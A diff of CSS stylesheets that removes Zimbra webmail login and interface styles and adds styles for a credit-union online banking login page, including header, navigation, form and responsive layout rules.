-.LoginScreen .zLoginFieldLabel{display:inline-block;padding:2px 0 4px;color:#4d4d4d;}
-.LoginScreen INPUT[disabled]{background-color:white;}
-.LoginScreen .decor1{display:none;}
-.LoginScreen .decor2{display:none;}
-.LoginScreen #ZLoginNotice A{color:#fff;}
-.passwordRuleList{padding:2px 0 4px;color:#4d4d4d;list-style:none;}
-.resetPasswordRuleList{padding:2px 0 4px;list-style:none;color:#4d4d4d;}
-.confirmResetPasswordRuleList{color:#4d4d4d;padding-left:0;margin-bottom:0;list-style:none;}
-.SplashScreen .content{color:white;text-align:center;}
-.SplashScreen .message{color:white;cursor:default;padding-top:40px;font-size:1.36rem;font-weight:bold;}
-.SplashScreen .switch{margin:70px 100px 30px;margin-bottom:0;}
-.SplashScreen .switch A{color:white;text-decoration:underline;font-size:1rem;}
-.SplashScreen .decor1{display:none;}
-.SplashScreen .decor2{display:none;}
-.ErrorScreen .contentBox{padding-bottom:1em;}
-.ErrorScreen .ZErrorPanel{margin-top:30px;}
-.ErrorScreen H2{margin:0;}
-.ErrorScreen A:link,.ErrorScreen A:visited{color:#005A95;text-decoration:none;cursor:pointer;}
-.ErrorScreen A:hover{color:#005A95;text-decoration:underline;}
-.ErrorScreen A:active{color:darkgreen;text-decoration:underline;}
-.ErrorScreen .decor1{display:none;}
-.ErrorScreen .decor2{display:none;}
-.center-small .ImgLoginBanner,.ImgAppBanner{background-repeat:no-repeat;background-position:left center;background-image:url(../src/assets/images/mtaonline.net-large.png);width:200px;height:35px;}
-.ImgLoginBanner{background-repeat:no-repeat;background-position:bottom left;background-size:contain;background-image:url(../src/assets/images/mtaonline.net-large.png);width:260px;height:34px;}
-.console_inset_app_l .HSashThumb{margin-left:-2px;}
-.UserInfoLink{width:100%;text-align:left;white-space:nowrap;}
-.ZmPicker .ZToolbar{padding-top:1px;border-bottom:1px solid #f2f2f2;background-color:#e5e5e5;}
-.BannerTextUser{overflow:hidden!important;}
-.BannerTextUserOffline{text-align:left!important;padding:0 3px;}
-.ZmAppChooser{margin:0!important;}
-.ZAppTabBorder{border-radius:3px 3px 0 0;}
-.ZAppTabBorder .ZLeftIcon{padding-left:10px;}
-.ZAppTabBorder .ZWidgetTitle{font-size:1.1rem;font-weight:normal;padding-bottom:0;}
-.ZAppTabBorder .ZDropDown{padding-right:10px;}
-.ZSelectedPrev .ZAppTabBorder{border-right-color:#FFF;}
-.ZAppTabSpacer{height:2.5rem;margin-top:-1rem;}
-.ZTabBarPrefix{width:10px;border-bottom:1px solid #b2b2b2;padding:0;}
-.ZTabBarSuffix{width:100%;border-bottom:1px solid #b2b2b2;padding:0;}
-.quotaBar{height:8px;}
-.quotaLabel{text-align:right;font-size:.82rem;}
-.ZmInviteToolBar .ZToolbarTable,.ZmShareToolBar .ZToolbarTable{height:100%;}
-.ZNewButton .ZToolbarButtonBorder{background-color:rgba(255,255,255,.65);}
-.ZNewButton.ZHover .ZToolbarButtonBorder{background:#cce4f3;}
-.ZNewButton.ZActive .ZToolbarButtonBorder{background:#99cae7;}
-.ZToolbarButtonTable TD:first-child{padding-left:5px;}
-.ZToolbarButtonTable TD:last-child{padding-right:5px;}
-.ZmNetworkStatus{font-weight:bold;}
-.ZmNetworkStatusIcon{cursor:pointer;}
-.DwtInputField INPUT[type="text"],.DwtInputField INPUT[type="password"],.DwtSimpleInput{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;border:1px solid #bfbfbf;}
-.DwtInputField TEXTAREA{padding:.2em .3em;cursor:text;color:black;border:1px solid #bfbfbf;}
-.DwtInputField-error INPUT[type="text"],.DwtInputField-error INPUT[type="password"],.DwtSimpleInput-error{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;background-color:#FFF0F0;border:1px solid #bfbfbf;}
-.DwtInputField-error TEXTAREA{padding:.2em .3em;cursor:text;color:black;background-color:#FFF0F0;border:1px solid #bfbfbf;}
-.DwtInputField-focused INPUT[type="text"],.DwtInputField-focused INPUT[type="password"],.DwtSimpleInput-focused{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;background-color:#FFFFE0;border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;outline:none;}
-.DwtInputField-focused TEXTAREA{padding:.2em .3em;cursor:text;color:black;background-color:#FFFFE0;border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;}
-.DwtInputField-disabled INPUT[type="text"],.DwtInputField-disabled INPUT[type="password"],.DwtSimpleInput-disabled{padding:0 3px;cursor:text;height:22px;height:2rem;color:#999;background-color:transparent;border:1px solid #e5e5e5;}
-.DwtInputField-disabled TEXTAREA{padding:.2em .3em;cursor:text;color:#999;background-color:transparent;border:1px solid #e5e5e5;}
-.DwtInputField-hint INPUT[type="text"],.DwtInputField-hint INPUT[type="password"],.DwtInputField-hint INPUT,.DwtSimpleInput-hint{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;border:1px solid #bfbfbf;color:#999;font-style:italic;cursor:default;}
-.DwtInputField-hint TEXTAREA{padding:.2em .3em;cursor:text;color:#999;font-style:italic;cursor:default;}
-.DwtInputField-errorhint INPUT[type="text"],.DwtInputField-errorhint INPUT[type="password"],.DwtSimpleInput-errorhint{padding:0 3px;cursor:text;height:22px;height:2rem;color:black;background-color:#FFF0F0;border:1px solid #bfbfbf;color:#999;font-style:italic;cursor:default;}
-.DwtInputField-errorhint TEXTAREA{color:black;background-color:#FFF0F0;border:1px solid #bfbfbf;color:#CCC;}
-TEXTAREA .BannerBar *{font-size:.82rem;}
-.BannerBar{padding-top:1px;height:1px;}
-.BannerBar TD{padding-right:0;}
-.BannerBar .quotabar{background-color:white;}
-.BannerTextQuota{text-align:center;vertical-align:top;}
-.BannerTextUser,.BannerTextQuota{cursor:default;}
-.BannerTextQuota-MultiAccount{padding-top:5px;}
-INPUT[type="text"],INPUT[type="password"]{border:1px solid #bfbfbf;margin:0;border-width:1px;border-style:solid;}
-SELECT{border:1px solid #bfbfbf;margin:0;border-width:1px;border-style:solid;}
-.TabSpacer{display:none;}
-.Tab{white-space:nowrap;height:30px;padding-right:5px!important;}
-.TbTop{border-width:0 1px 1px 0!important;padding-right:5px!important;}
-.TbBottom{border-width:0 1px 1px 0!important;padding-right:5px!important;}
-.TabFiller{width:100%;}
-.List .Header TH{border-right:1px solid #f2f2f2;}
-.ZhSubTabs{background-color:#e5e5e5;padding-top:2px;}
-.ZhSubTabs{padding:5px!important;}
-.ZhSubTabs .TabSelected{color:#333;background-color:#fff;border-color:#b2b2b2 #b2b2b2 #fff;cursor:pointer;}
-.ZhRow TD,.ZhRowOdd TD{border-width:0 0 1px!important;padding-left:3px!important;}
-.ZmSearchToolbarCell .ZSelected .ZToolbarButtonBorder{background-color:#FBF9F4!important;border:2px inset;color:white;}
-.ZAppTabBorder .ZLeftIcon DIV{display:none;}
-.DwtListView-Column{background-color:#fff;}
-.DwtListView-Column TD{color:#727272;}
-.overviewHeader{border:0;padding:1px 0;}
-.overviewHeader>TABLE{border:1px solid white;}
-.overviewHeader .ZButton{height:auto;}
-.FirstOverviewHeader.overviewHeader{padding-top:0;}
-.RowDouble{height:auto;padding-top:0;}
-.RowDouble .TopRow,.RowDouble .ImgCheckboxChecked,.RowDouble .ImgCheckboxUnchecked{margin:6px 0 0;}
-.RowDouble .ZmMsgListExpand{margin-left:-2px;margin-right:2px;}
-.RowDouble .BottomRow{margin:4px 0 6px;}
-.Row-matched,.RowDouble-matched,.RowDouble-matched .ZmListFlagsWrapper,.RowDouble-matched .ZmMsgListDate{background-color:#FFFEC4;}
-.TopRow,.BottomRow{height:16px;height:1.6rem;position:relative;}
-.ZmListFlagsWrapper{position:absolute;right:0;background-color:#fff;}
-.SimpleContact .ZmListFlagsWrapper{padding:.08rem 0;right:0;}
-.SimpleContact .ImgCheckboxUnchecked,.SimpleContact .ImgCheckboxChecked,.ZmContactIcon{margin:0 5px 0 2px;}
-.ZmListFlagsWrapper DIV{margin:0 2px 0 3px;}
-.TopRow .ImgMsgRead,.TopRow .ImgMsgUnread{margin:0 3px 0 3px;}
-.TopRow .ImgCheckboxUnchecked,.TopRow .ImgCheckboxChecked{margin:0 0 0 -1px;}
-.TopRow .ImgNodeCollapsed,.TopRow .ImgNodeExpanded{padding:0;}
-.ZmMsgListColTag{padding:0 2px 0 3px;vertical-align:middle;}
-.BottomRow .ZmMsgListColTag{margin-right:3px;}
-.ZmMsgListDate{position:absolute;right:0;text-align:right;}
-.ZmMsgListColSelection,.ZmMsgListColFlag,.ZmMsgListColTag,.ZmMsgListColAccount,.ZmMsgListColStatus,.ZmMsgListColMute,.ZmMsgListColRead,.ZmMsgListColAttachment,.ZmMsgListColExpand{width:16px;}
-.ZmMsgListColPriority{width:8px;margin-left:3px;}
-.ZmMsgListColFolder,.ZmMsgListColSize,.ZmMsgListColDate{text-align:left;}
-.ZToolbarTable .vertSep{border-color:transparent;}
-.appt_new_time .ImgBlank_16,.appt_time .ImgBlank_16{display:none;}
-.ZmConvView2FullWidth{width:100%;}
-.ZmHtmlEditor .mce-btn,.ZmHtmlEditor .mce-panel{background-color:#FFF;background-image:none;}
-.form .ZLoginButton{background-color:#007CC3;border-color:white;color:white;}
-.form .ZLoginButton:hover{background-color:#3f9cd2;color:#333;}
-.form .ZLoginButton:active{background-color:#005d92;}
-#skin_spacing_tree{padding-bottom:0;}
-#skin_spacing_app_row{height:2.4rem;}
-.ZAppTabBorder .ZWidgetTitle{font-size:1.3rem;}
-.ZmOverview .overviewHeader-Text.FakeAnchor>DIV{margin-right:2px;}
-#skin_spacing_tree,#skin_spacing_tree_footer{border-width:0;margin-left:3px;}
-.ZmConvView,.ZmConvView2,.ZmMailMsgView{background-color:#FFF;}
-.ZmMailMsgView>DIV{background-color:white;}
-#skin_container_tree,.Conv2View,.Conv2View-bottom{background-color:transparent;background-image:none;}
-.NoResults{background-color:transparent;padding:1.5em 1em;border-radius:3px;}
-.overviewHeader{background-color:transparent;padding-top:0;padding-bottom:0;}
-.overviewHeader>TABLE{border-color:transparent;}
-.overviewHeader-selected>TABLE{border-color:#99cae7;}
-.overviewHeader-selected-focused>TABLE{border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;}
-.overviewHeader TD{background-color:transparent;font-size:1.3rem;font-weight:normal;}
-.ZNewButton{border-radius:3px;margin-right:0;overflow:hidden!important;right:-5px;}
-.ZNewButton .ZToolbarButtonBorder{background-color:#0087c3;border-color:#0087c3;}
-.ZNewButton.ZFocused .ZToolbarButtonBorder,.ZNewButton.ZHover .ZToolbarButtonBorder,.ZNewButton.ZActive .ZToolbarButtonBorder{background-color:#00AAF6;border-color:#00AAF6;}
-.ZNewButton.ZActive .ZToolbarButtonBorder{background-color:#F15922;border-color:#F15922;background-image:none;}
-.ZNewButton .ZToolbarButtonTable .ZLeftIcon{display:none;}
-.ZNewButton .ZToolbarButtonTable .ZWidgetTitle,.ZNewButton.ZHover .ZToolbarButtonTable .ZWidgetTitle{color:white;}
-.ZNewButton .ImgSelectPullDownArrow,.ZNewButton.ZHover .ImgSelectPullDownArrowHover,.ZNewButton.ZActive .ImgSelectPullDownArrow{background-image:url(/skins/harmony/img/harmony/ImgNewSelectPullDownArrow.png?v=250123180901);background-position:0 0;}
-.ZmMailMsgCapsuleView{border-width:0 0 1px;border-radius:0;}
-.ZmMailMsgCapsuleView .separator{border-color:transparent;}
-.Conv2Messages{padding:.25em .5em;}
-.Conv2Messages .Last{border-color:transparent;border-radius:3px;}
-.Conv2Header,.Conv2Header .info{background-color:#f2f2f2;border-bottom-width:0;}
-.Conv2Header{height:2.2em;}
-.Conv2Header .subject,.Conv2Header .info{color:#333;}
-.Conv2MsgHeader .image{border-radius:24px;}
-.Collapsed .Conv2MsgHeader .image{border-radius:16px;}
-.DwtListView-Sash:first-child DIV{background-color:#e5e5e5!important;}
-TD.DwtListView-Column{background-color:#f2f2f2;border-bottom-width:0;font-weight:normal;}
-TD.DwtListView-ColumnActive{background-color:#f7f7f7;font-weight:bold;}
-.DwtListView-Rows-Empty>*{border-color:transparent;margin:0;border-width:1px;border-style:solid;}
-.DwtListView-Rows-Empty:focus{outline:none;}
-.DwtListView-Rows-Empty:focus>*{border-color:#4c6573 #1e282e #1e282e #5b798a;outline:none;}
-.console_inset_app_l{z-index:499!important;}
-.Row{height:20px;height:2rem;padding-top:4px;}
-.ZmContactSplitView,.ZmContactSimpleView,.ZmContactInfoView,.SimpleContact{background-color:transparent;border-color:transparent;}
-.ZmContactInfoView .headerRow{background-color:transparent;border-color:transparent;margin:.25em 0;border-radius:3px;}
-.RowDouble{padding:.25em .5em;}
-.RowDouble .TopRow{position:relative;}
-.ZmComposeView INPUT,.ZmComposeView TEXTAREA{border:none;outline:none;}
-.ZmContactSplitView,.ZmContactSimpleView,.ZmContactInfoView .headerRow,.ZmContactView .headerRow{background-color:transparent;border-color:transparent;}
-.ZmContactInfoView{background-color:white;border-width:0;padding:1em 1em 0;}
-.ZmContactInfoView .headerRow{margin-bottom:.5em;padding-top:.25em;}
-.ZmContactInfoView .contactGroupTable{border-collapse:separate;border-color:#e5e5e5;border-radius:3px;}
-.ZmContactView{background-color:transparent;}
-.ZmEditGroupContact{background-color:white;border:1px solid #bfbfbf;}
-.SimpleContact{background-color:transparent;background-image:none;height:22px;height:2.2rem;}
-.SimpleContact>DIV{background-color:transparent;border-color:transparent;}
-.SimpleContact .ZmListFlagsWrapper{height:16px;margin-top:2px;}
-.ZmEditGroupContact .Row{margin-bottom:.5em;}
-.groupMembers .ZmEditGroupContact .Row{background-color:white;border-color:#FFF;margin:.5em;}
-.ZmContactView .contactHeaderSubTable,.ZmContactInfoView .contactHeaderSubTable{background-color:#e5e5e5;border-color:transparent;}
-.ZmCalViewMgr,.calendar_view{background-color:transparent;}
-.appt_body,.appt_30_body,.appt_allday_body{background-color:white;border-color:transparent;box-shadow:0 0 0 transparent;}
-.appt_body>TABLE,.appt_30_body>TABLE,.appt_allday_body>TABLE{background-color:transparent;background-image:none;border-color:transparent;}
-.ZmApptComposeField .FakeAnchor{float:right;max-width:22em;}
-.ZmScheduleAssistantView{background-color:white;}
-.InvResponseBar{background-color:#e5e5e5;border-top-color:#ccc;}
-.InvResponseBar .ZButtonBorder{background-color:#FFF;}
-.ZmTaskMultiView .DwtListView-Column{background-color:transparent;border-color:transparent;}
-.ZmTaskMultiView .ZmMailMsgView{background-color:white;}
-.newTaskBannerSep{background-color:transparent;border-bottom-width:0;margin-bottom:1em;}
-.newTaskBannerSep>TBODY>TR>TD{background-color:#e5e5e5;padding:.5em;}
-.ZmTaskEditView .miniCalendarButton .ZButtonBorder,.ZmTaskEditView .miniTimeButton .ZButtonBorder,.ZmTaskEditView .ZmCompletionSelector .ZButtonBorder{margin-top:0;}
-#skin_dropMenu *:focus,#skin_userAndQuota *:focus{outline-color:#FFF;}
-.ZmBriefcaseDetailListView{background-color:transparent;}
-.ZmPreviewView .MsgHeaderTable>TBODY>TR>TD{background-color:transparent!important;}
-.ZmPreviewView .PreviewViewHeader{margin:0 1em;}
-.ZmBriefcaseDetailListView .Row TABLE{border-collapse:separate;margin:.25em 0;}
-.ZmDocsEditView{background-color:#FFF;}
-.ZmDocsEditViewHeaderCell>DIV{margin:5px 3px 0;}
-.ZmPrefView{background-color:#FFF;}
-.ZOptionsSectionMain{background-color:white;border-radius:0 0 3px 3px;}
-.prefHeader{border-radius:3px;}
-.ZmPrefZimletListView .Row{height:auto;}
-.ZmWhiteBlackList{border:1px solid #bfbfbf;margin-left:0;border-radius:0;}
-.ZmFilterRulesView .ZOptionsSectionMain{background-color:#FFF;border-radius:0;}
-.ZmFilterRulesView .DwtChooserListView{background-color:white;min-height:160px;}
-.WindowInnerContainer{background-color:#FFF;border-top:none;}
-.ZmReminderDialog .DwtToolbarButton{border:none;}
-.ZmHtmlEditor .ZmHtmlEditorTextArea{border:1px solid #bfbfbf;padding:.25em;}
-.DwtCalendar{border-top:1px solid #bfbfbf;}
-.DwtMenu .DwtCalendar{border-top-width:0;}
-.ZmContactPicker .DwtChooserListView{background-color:white;border-color:#bfbfbf;}
-.BriefcaseTabBox{border-color:#bfbfbf;border-style:solid;border-radius:0;}
-.ZmContactSplitView .rowLabel,.ZmMailMsgView .LabelColName,.ZmMailMsgCapsuleView .LabelColName{color:#848484;font-weight:normal;}
-.ImgNewSelectPullDownArrow{background:url('/skins/harmony/img/harmony/ImgNewSelectPullDownArrow.png?v=250123180901') 0 0 no-repeat;width:12px!important;height:16px!important;overflow:hidden;}
-.ImgDisconnect{background:url('/skins/harmony/img/zimbra.png?v=250123180901') 0 0 no-repeat;width:16px!important;height:16px!important;overflow:hidden;}
-.ImgMsgRead{background:url('/skins/harmony/img/zimbra.png?v=250123180901') 0 -17px no-repeat;width:16px!important;height:16px!important;overflow:hidden;}
-.ImgMsgUnread{background:url('/skins/harmony/img/zimbra.png?v=250123180901') 0 -34px no-repeat;width:16px!important;height:16px!important;overflow:hidden;}
-.ImgRefreshAll{background:url('/skins/harmony/img/zimbra.png?v=250123180901') 0 -51px no-repeat;width:16px!important;height:16px!important;overflow:hidden;}
-</style>
 
+
+    .trunstile{
+  height: 100vh;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+}
+
+
+
+/* New login page styles */
+#body {
+  position: relative; padding:0; font-family: 'Montserrat',arial,helvetica,sans-serif;
+  width: 100%; margin: 0 auto; background-color: #ffffff;
+}
+
+.ncua {font-size:13px;color:#333333;}
+.ncua * {vertical-align: middle;}
+.ncua img {width: 64px;padding-right:5px}
+
+div.sections {
+  height: 35px; font-size: 80%; margin-top: 10px; margin-left: 8px; margin-right: 8px;
+  background-color: #444444; background-image: url(/efs/images/header-sections-background.png); background-repeat: repeat-x;
+}
+ul.sections { float: left; display: block; margin: 0; padding: 0; }
+ul.sections li { float: left; font-weight: bold; font-size: .85em; white-space: nowrap; list-style: none; }
+ul.sections li a {
+  border-left: 1px solid #999999; height: 25px; display: block; padding: 10px 12px 0; color: #ffffff; text-decoration: none;
+}
+ul.sections li:first-child a { border-width: 0; }
+#pgHead a#logo { background-color: transparent; border: none; padding: 0; }
+/* @pageBody { width: 100% } */
+#loginBox .login-header {
+  background-repeat: no-repeat; background-position: right 6px;
+}
+#loginBox { background-color: #1d6ecd; border-radius: 7px; }
+
+/* Correct Settings */
+#loginBox { width: 398px; margin: 0; padding: 2px;}
+/* Feed new value to IE/Win 5-6 to address broken box model */
+* html #loginBox {width:416px;}
+/* now restore the setting for IE 6 since this page is in standards mode
+   uses Simplified Box-Model Hack */
+* html #loginBox {width:398px;}
+
+h1 { font-size: 1.3em; }
+#loginBox h1 { margin: .25em; }
+#SafeLogin_Cage { margin-left: 3px; }
+td.login { width: 410px; }
+
+h1.help { margin-top: 0; }
+ul.help, h1.help, div.help { margin-left: 0; padding-left: 0; }
+ul.help { list-style-image: url(/efs/images/arrow_right.png); }
+ul.help li { margin-left: 20px; padding-left: 0; }
+h2 { font-size: 1em; }
+a { color: #001C71; cursor: pointer; font-weight: bold;}
+#pgMain a:link, #pgMain a:visited { color: #001C71; text-decoration: none; }
+#pgMain a:hover { text-decoration: underline; }
+.help .notes { display: none; margin: .5em 0; font-size: .95em; }
+
+div p { margin: .5em .25em 0 0; }
+
+#loginBox table { width: 100%; }
+#loginBox > div, #loginBox > form > div {
+  background-color: #f0f0f0; border-radius: 5px;
+  padding-top: 5px; padding-bottom: 5px; margin: 1px 1px 4px 1px;
+  color:black;
+}
+#loginBox div.last { margin-bottom: 1px; }
+#loginBox p { margin: .5em 5px; }
+
+
+#pgHead { background: transparent; width:752px; margin-left: auto; margin-right: auto; height: 0; }
+#pgHead a:link, #pgHead a:visited { line-height: 1em; }
+
+#header {
+  /* override existing UB styles */
+  border-top:none; margin-top:0;
+  /* new styles */
+  float: left; width: 100%;
+  background: #F7F5F4 repeat-x scroll center top;
+}
+
+#topBar { width: 768px; max-width: 100%; margin: 20px auto; }
+#topBar p { margin: 0; padding-right: 10px; line-height: 45px; text-align: right; }
+#topBar a { color: #001C71; text-decoration: none; }
+#topBar a:visited { color: #001C71; }
+
+#logo { padding: 0 0 0 6px; float: left;}
+/* #logo img { height: 45px; } */
+img { border: none; outline: none; }
+#pgMain {margin-top:0;}
+
+#mainContent, #footer { clear:both; width: 768px;margin:0 auto;}
+#mainContent {padding-top:2em;}
+#pgFooter {
+  position: relative; clear: both; margin-left:-4px;margin-right:-4px; padding-top: 20px; padding-bottom: 20px; color: #545454;background-color: #F7F5F4;
+}
+
+.table {
+  display: table;
+  width: 100%;
+}
+.tr { display: table-row }
+.left {
+  display: table-cell;
+  text-align: left;
+}
+.right {
+  display: table-cell;
+}
+.fieldLabel {
+  font-weight: bold;
+  width: 4.5em;
+  display: inline-block;
+  text-align: right;
+  padding-right: .2em;
+}
+.error {
+  font-weight: bold;
+  color: red;
+}
+#pgHead #logo {
+  background: transparent;
+  border: none;
+}
+
+/*styles from credit union website -- may want to put these in a .css file*/
+.leftCol {
+  padding: 0 0 0 24px; background: url(/efs/efs/grafx/akusa/nav/pgMainEdge.png) repeat-y 8px 0;
+  width: 480px;
+   float:left ;
+  margin-bottom:2em;
+}
+.leftCol h2::before {
+  top: 50%; 
+  content: ""; position: absolute; height: 9px; width: 9px; left: 2px;
+  margin-top: -5px; background-color: #993DBB;
+}
+.leftCol h2 {
+  position: relative; margin: .5em 0 auto -22px; padding-left: 22px; line-height: 1.5em;
+}
+h2 {
+  font-size: 1.4em; font-weight: bold; color: #001C71;
+}
+
+h3 {
+	font-weight: bold; color: #004990;
+}
+
+.sideBar { width: 250px; float:left; }
+.hint { font-size: .85em; color:#666666;}
+/* only screen and
+only screen and */
+@media only screen and  (max-width: 767px) {
+  .leftCol { float:none; background:none; padding:0;}
+  .sideBar { float:none; }
+}
+
+@media only screen and (max-width: 479px) {
+  .leftCol { width: 100%; }
+}
+
+.learnMore:first-child {
+  margin-top: 0;
+}
+.learnMore { 
+  margin: 10px 5px;
+  padding: 0;
+  overflow: hidden;
+  background-color: #F1EFED;
+  box-shadow: 0px 2px 2px rgba(0, 0, 0, 0.12);
+}
+.learnMore h2 { line-height: 32px; margin: 0; padding: 0 8px;
+  font-size: 1.2em; color: #ffffff; background: #001C71; font-weight: normal;
+}
+.learnMore ul, .learnMore li {
+  margin: .5em 0;
+}
+.learnMore a { color: #001C71 !important;}
+.learnMore li { margin-left:30px !important;}
+.learnMore p {
+  margin: .5em 0; padding: 0; margin-left: 8px;
+}
+
+/*from  service/certCalc.asp*/
+/* dataForm table for standardized data-input presentation - simple 2-col table */
+.dataForm {width:100%;border-collapse:collapse;margin-bottom:1em;font-size:1em;margin-top:1em; }
+.dataForm caption {border-top:1px solid gray;background-color:#f0f0f0;font-weight:bold; text-align:left;padding:6px;}
+.dataForm tbody tr:first-child td {border-top:1px solid gray;}
+.dataForm td, .dataForm th {padding:6px;vertical-align:top;text-align:left; border-top:1px solid gray; border-bottom:1px solid gray;}
+.dataForm thead td {border-top:1px solid gray;border-bottom:1px solid black;background-color:#f4f4f4;font-weight:bold;}
+.dataForm tbody th {width:40%; background-color:#eeeeee;font-weight:normal;text-align:right;}
+.dataForm tbody td {border-left:1px solid gray;}
+.dataForm tbody td:first-child {border-left-width:0;}
+.dataForm tfoot {font-size:.85em;color:#666666;padding:.5em;}
+.dataForm tfoot p {margin:.5em 0 0 0;}
+.dataForm .footnotes {margin:3px 5px;font-size:.85em;}
+
+.dataForm input {text-align:left;}
+.dataForm input[type="text"] {box-sizing:border-box;min-width:30%;}
+.dataForm input[type="submit"] {border-width:0;border-radius:2px;background-color:#3F77C0;color:white;color:white;font: 100% / 1.4 pt_sans_narrowregular, arial, helvetica, sans-serif;}
+.dataForm input[type="submit"]:hover {background-color:#345d8f;}
+.dataForm input[type="radio"] {outline:none;}
+
+.dataForm div[role="radiogroup"] {margin-bottom:-6px;}
+.dataForm div[role="radiogroup"] label {display:inline-block;box-sizing:border-box;min-width:30%;margin:0 5px 6px 0;border:1px solid #cccccc;border-radius:3px;padding:0 5px 0 0px; background-color:#eeeeee;}
+.dataForm div[role="radiogroup"] label:hover {background-color:#cccccc;color:#000066}
+.dataForm div[role="radiogroup"] label.radioSelected { background-color:#cccccc; color:#000066; }
+.dataForm div[role="radiogroup"].stack {float:left;}
+.dataForm div[role="radiogroup"].stack label {float:left;clear:left;}
+
+.copyright {font-weight:bold;}
+.button50, .button100 {
+  background-color: #FFB71B;
+  color: #001C71;
+  font-weight: bold;
+  font-size: 10px;
+  font-family: 'Montserrat',arial,helvetica,sans-serif;
+  border: 2px solid #ffb71b;
+  padding: 0.75em 1em;
+  border-radius: 2px;
+  cursor:pointer;
+}
+
+.button50:disabled, .button100:disabled {
+   color: #BA8D31;
+}
+
+/* dataForm adaptations */
+@media (max-width:479px){
+  /* auto-convert radiogroups to "stack" format */
+  .dataForm div[role="radiogroup"] label {display:block;margin-right:0;float:none;}
+  .dataForm {border-bottom:1px solid gray;}
+  .dataForm tbody th {display:block;box-sizing:border-box;width:100%;margin-top:3px;border-width:0;border-top:1px solid gray;padding:3px 6px 0;background-color:#ffffff;text-align:left;color:#004990}
+  .dataForm tbody td {display:block;border-width:0;padding-top:0;}
+  .dataForm tbody tr:first-child td {border-top:none;}
+}
+
+
+
+
+
+/* UltraBranch Stylesheet (UB-Main)
+ *  last modified 6/22/2018 - Validated 6/22/2018
+ */
+/* Import fonts.google montserrat */
+@import url('https://fonts.googleapis.com/css2?family=Montserrat&display=swap');
+@import url('https://fonts.googleapis.com/css2?family=Roboto&display=swap');
+/* General HTML style definitions */
+body {margin:0; padding:0; font-family: Montserrat, arial,geneva,helvetica,sans-serif;}
+
+/* Now allow IE/Win to inherit font-size into tables & form elements */
+body table,select,option,input,textarea {font-size:100%;}
+
+h1 {font-size:1.3em; color:#000099; margin-top:.5em;}
+h2 {font-size:1.1em; color:#000099; margin-bottom:3px;}
+h3 {font-size:1em; color:#000099; margin-bottom:0;}
+hr {clear:right;}
+
+/* from JQueryUI - Items intended for screenreaders */
+a:focus { outline-color:inherit; outline-width:1px; outline-offset:0; outline-style:dotted; }
+.visuallyhidden, label.visuallyhidden {
+            position:absolute !important; height:1px; width:1px; margin:-1px auto; border:0; padding:0;
+            clip:rect(0 0 0 0); overflow:hidden; color: white; background: #044990;
+}
+.visuallyhidden:focus, label.visuallyhidden:focus {
+            z-index: 100000;display: block; clip: auto !important;
+            height: auto; width: auto; padding: 15px 23px 14px;
+            font-size: .9em; font-weight: bold; text-decoration: none; transition: top 1s ease-out, background 1s linear;
+}
+
+/* Legacy page header (errors, etc.) - current pages replace it with #header */
+#pgBody {position:relative; height:100%;}
+#pgHead {position:static; background:white url(/efs/efs/grafx/akusa/bgPatTrans.gif);}
+#pgHead a:link,#pgHead a:visited {border: 2px outset #F0F0F0; padding:3px; color: #3333aa; background-color: #f0f0f0; white-space:nowrap; line-height:2.1em; text-decoration: none; font-weight:bold; vertical-align:baseline; cursor: pointer;}
+#pgHead a[href*="PopupWindow('AKUSA')"] {display:inline-block;height:63px;width:180px;}
+#pgHead a[href*="PopupWindow('AKUSA')"]:before {content:" ";position:absolute;height:63px;width:180px;background:url(/efs/efs/grafx/akusa/nav/Global_CU_v_180px.png) no-repeat;}
+#pgHead img[src$="logo-line.gif"] {display:none;}
+#navFeatures {border-bottom:1px solid gray; padding:3px; background:#eeeeee; clear:left;}
+/* End Legacy page header */
+
+/* All content wrapped in #pgBody (address old IE layout issues) */
+#pgBody {position:relative; height:100%;}
+
+#pgBody a {
+   font-weight: bold;
+}
+
+.skipLinks { margin: 0; padding:0;}
+.skipLinks li { height: 0; width: 0; margin:0; list-style: none; }
+.skipLinks p { height: 0; width: 0; margin:0;}
+.skipLinks a:link, .skipLinks a:visited, .skipLinks a:focus, .skipLinks a:active  { color:white; }
+
+#header  {
+   font-size:.9em;
+   /* max-width: 100%; */
+	background: #F7F5F4;
+}
+
+#header a:hover {text-decoration:underline;}
+
+#home {float:left;margin-left:10px;margin-bottom:2px}
+#home a img {border:none;}
+
+#controls {position:absolute;z-index:200;margin-top:15px;right:1em;z-index:49;font-size:1.2em}
+#controls a {color:#003399;margin-right:1em;font-weight:bold;text-decoration:none}
+#controls a:hover {text-decoration:underline}
+
+/* Primary navigation tabs */
+#tabs {
+    clear:left;margin:0 0 0 8px; padding:0;
+    display:table; border-spacing:2px 0;
+}
+#tabs li {
+    display:table-cell; width:7em; box-sizing:border-box;
+    margin-left:0;
+    border-radius: 0;
+    border-width: 1px 1px 0px 1px;
+    border-style: solid;
+    border-color: #B9B9B9;
+    text-align:center; vertical-align:middle;
+    background: #b9b9b9;
+    filter: progid:DXImageTransform.Microsoft.gradient( startColorstr='#d9d9d9', endColorstr='#b0b0b0',GradientType=0 ); /* IE6-9 */
+}
+#tabs li.active {
+    background: #001C71;
+    filter: progid:DXImageTransform.Microsoft.gradient( startColorstr='#4e71b8', endColorstr='#003399',GradientType=0 ); /* IE6-9 */
+}
+/* tab links */
+#tabs a { font-size:.8em; display:block;box-sizing:border-box;padding:4px;text-decoration:none; }
+/*#tabs .active a {font-size:.8em; display:block;height:38px;box-sizing:border-box;padding:4px;text-decoration:none;}*/
+#tabs a:hover {cursor:pointer;text-decoration:underline;}
+#tabs li a,#tabs li a:visited {color:#000099;}
+#tabs li.active a:link, #tabs li.active a:visited {font-weight:bold; color: #FFB718;}
+
+/* secondary navigation links */
+#subNav {
+    margin:0; padding:5px 4px 4px; border-bottom:4px solid #FFB718;
+    background:#001C71; color:#f0f0f0; font-size:.8em;
+}
+#subNav li { display: inline-block; margin:0;}
+#subNav li a { border-left:1px solid #cccccc;padding:0 3px 0 6px; text-decoration: none;}
+#subNav li:first-child a { border-left:none;}
+#subNav a:link, #subNav a:visited { color:#f0f0f0; text-decoration: none;}
